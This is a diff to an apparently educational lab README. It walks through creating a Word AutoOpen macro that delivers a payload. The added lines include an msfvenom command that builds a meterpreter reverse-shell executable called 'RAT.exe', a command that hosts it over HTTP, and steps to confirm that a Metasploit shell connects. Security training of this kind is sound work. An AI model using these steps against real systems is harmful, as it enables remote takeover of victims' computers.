@@ -7,11 +7,24 @@
 # 🌲Steps🌲 
 
 1. Open Word and navigate to View > Macros > View Macros
+<img width="371" height="158" alt="image" src="https://github.com/user-attachments/assets/7aacf9f5-2e7b-468c-866d-4db679a796e3" />
+
 2. Enter "AutoOpen" as the Macro Name and click Create
+<img width="352" height="190" alt="image" src="https://github.com/user-attachments/assets/dfdb5954-1f82-46b6-bbd1-d9e132a7ba19" />
+
 3. In the VBA editor, delete the default content and paste the provided macro code
 4. Replace the placeholder IP address (YOUR_ACTUAL_IP) with the IP address of your attack VM
+<img width="530" height="297" alt="image" src="https://github.com/user-attachments/assets/d74feaac-5466-49f6-8d37-56ddabb9a0bc" />
+
+
 5. Set up your Metasploit listener to receive the connection
+   * `msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<KALI_IP> LPORT=6666 -f exe > RAT.exe`
+   * `cd ~/Desktop`
+   * `python3 -m http.server 8000`
+<img width="611" height="246" alt="image" src="https://github.com/user-attachments/assets/dafa2351-9ad4-4901-9079-8119fcf4e377" />
+
 6. Click the Play button in the VBA editor to execute the macro
+
 7. Verify that a shell session is established in Metasploit
 8. Kill the Metasploit session and restart the listener for subsequent tasks
 
